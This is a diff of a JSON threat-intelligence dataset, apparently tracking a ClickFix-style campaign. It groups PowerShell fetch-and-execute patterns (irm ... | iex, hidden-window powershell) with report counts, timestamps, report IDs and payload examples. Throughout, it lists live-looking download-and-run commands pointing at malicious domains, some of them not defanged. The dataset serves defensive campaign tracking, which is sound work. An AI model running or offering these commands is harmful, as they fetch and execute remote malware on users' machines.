@@ -1,15 +1,11 @@
 [
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 69,
-    "ReportCount": 69,
-    "FirstSeen": "2026-11-28T21:40:52.729000+00:00",
+    "DistinctPayloadCount": 65,
+    "ReportCount": 65,
+    "FirstSeen": "2026-11-28T22:53:06.873000+00:00",
     "LastSeen": "2026-12-02T15:04:43.504000+00:00",
     "ReportIds": [
-      "cmx0xpoqb033i0oml8sjwv5va",
-      "cmx0ydaps03bx0oml29b1ke1c",
-      "cmx0yk8u703h30omlz53yvrhf",
-      "cmx0yl00a03jo0oml18un1w74",
       "cmx10akyf043g0oml1ojseymr",
       "cmx10nxpq04ap0omlbdjydasj",
       "cmx140llu060b0oml281xrmol",
@@ -108,15 +104,12 @@
       "irm 'codes-veri.beer/768a7c61cb7b74f4'|iex;",
       "irm 'codes-veri.beer/822a971cf0a2b955'|iex;",
       "irm 'codes-veri.beer/82b974e31e5f312f'|iex;",
-      "irm 'codes-veri.beer/84b20b969552e5ec'|iex;",
-      "irm 'codes-veri.beer/86f660a3b7d0fcb9'|iex;",
       "irm 'codes-veri.beer/906e6be9cab1f0c0'|iex;",
       "irm 'codes-veri.beer/9121999456729ee7'|iex;",
       "irm 'codes-veri.beer/94bc8b5c60e1af81'|iex;",
       "irm 'codes-veri.beer/98006ed3e2365a34'|iex;",
       "irm 'codes-veri.beer/9d9852bdb5585567'|iex;",
       "irm 'codes-veri.beer/9e9b33ba9d5e4e91'|iex;",
-      "irm 'codes-veri.beer/a316687d96e38625'|iex;",
       "irm 'codes-veri.beer/a32fff23a65c0122'|iex;",
       "irm 'codes-veri.beer/a4762c31263a8b4d'|iex;",
       "irm 'codes-veri.beer/a6c4330e632282a1'|iex;",
@@ -131,7 +124,6 @@
       "irm 'codes-veri.beer/c8ef810659113e68'|iex;",
       "irm 'codes-veri.beer/c97917edda291495'|iex;",
       "irm 'codes-veri.beer/cc5be68dff06c367'|iex;",
-      "irm 'codes-veri.beer/d0d8e6a6a4100cd9'|iex;",
       "irm 'codes-veri.beer/d1b5a1d0585dc188'|iex;",
       "irm 'codes-veri.beer/d68fc43cc30f162c'|iex;",
       "irm 'codes-veri.beer/d858298da3e97b3f'|iex;",
@@ -150,12 +142,11 @@
   },
   {
     "Pattern": "(irm '<URL>')|iex",
-    "DistinctPayloadCount": 25,
-    "ReportCount": 25,
-    "FirstSeen": "2026-11-28T22:08:32.254000+00:00",
+    "DistinctPayloadCount": 24,
+    "ReportCount": 24,
+    "FirstSeen": "2026-11-28T22:41:07.669000+00:00",
     "LastSeen": "2026-11-29T17:38:57.424000+00:00",
     "ReportIds": [
-      "cmx0yp98d03l60omlxtqndmop",
       "cmx0zv60r03ua0omlou6q7qfh",
       "cmx1005aq03v20omlppo8p5um",
       "cmx105orm03xs0oml2tjtrhvn",
@@ -185,7 +176,6 @@
       "(irm 'https://cfverification[.]com/8pchkbdes5/0092e398076894fb')|iex",
       "(irm 'https://cfverification[.]com/8pchkbdes5/014bbbbd8e24b58e')|iex",
       "(irm 'https://cfverification[.]com/8pchkbdes5/0273032ccfc498f2')|iex",
-      "(irm 'https://cfverification[.]com/8pchkbdes5/0c3859e5cf4da209')|iex",
       "(irm 'https://cfverification[.]com/8pchkbdes5/0e665d1845656fe6')|iex",
       "(irm 'https://cfverification[.]com/8pchkbdes5/3a4daf934c04cc2f')|iex",
       "(irm 'https://cfverification[.]com/8pchkbdes5/3b14c98570a36239')|iex",
@@ -591,22 +581,6 @@
     ]
   },
   {
-    "Pattern": "(irm '<URL>' -UserAgent 'WUA/<WUA_ID>' -Headers @{'X-WUA'='<WUA_ID>'})|iex",
-    "DistinctPayloadCount": 2,
-    "ReportCount": 3,
-    "FirstSeen": "2026-11-28T22:00:01.635000+00:00",
-    "LastSeen": "2026-12-02T02:55:57.262000+00:00",
-    "ReportIds": [
-      "cmx0yeb7i03dc0omlo3oqffuo",
-      "cmx2eozr80fsg0oml23nt8ndg",
-      "cmx5jafiz08ud0oml03h0a0bg"
-    ],
-    "PayloadExamples": [
-      "(irm 'https://cosmical2049[.]com/startapv2/f9b9bfb54f8b30ec' -UserAgent 'WUA/b1d0126493' -Headers @{'X-WUA'='b1d0126493'})|iex",
-      "(irm 'https://gfisoda[.]biz/clickfix/8e15947cbef29c2d' -UserAgent 'WUA/1d4b60ce98' -Headers @{'X-WUA'='1d4b60ce98'})|iex"
-    ]
-  },
-  {
     "Pattern": "powershell -nop -noni -windowstyle hidden \"&([scriptblock]::Create((iwr <URL> -useb).Content))\"; exit",
     "DistinctPayloadCount": 2,
     "ReportCount": 2,
@@ -687,6 +661,20 @@
     ],
     "PayloadExamples": [
       "powershell -w h \"iex(irm \\'fingerprint-veri[.]info/d8fc26fb3c8ae49a\\'); Start-Sleep -Seconds 30\"; exit"
+    ]
+  },
+  {
+    "Pattern": "(irm '<URL>' -UserAgent 'WUA/<WUA_ID>' -Headers @{'X-WUA'='<WUA_ID>'})|iex",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 2,
+    "FirstSeen": "2026-11-29T22:24:00.070000+00:00",
+    "LastSeen": "2026-12-02T02:55:57.262000+00:00",
+    "ReportIds": [
+      "cmx2eozr80fsg0oml23nt8ndg",
+      "cmx5jafiz08ud0oml03h0a0bg"
+    ],
+    "PayloadExamples": [
+      "(irm 'https://cosmical2049[.]com/startapv2/f9b9bfb54f8b30ec' -UserAgent 'WUA/b1d0126493' -Headers @{'X-WUA'='b1d0126493'})|iex"
     ]
   },
   {
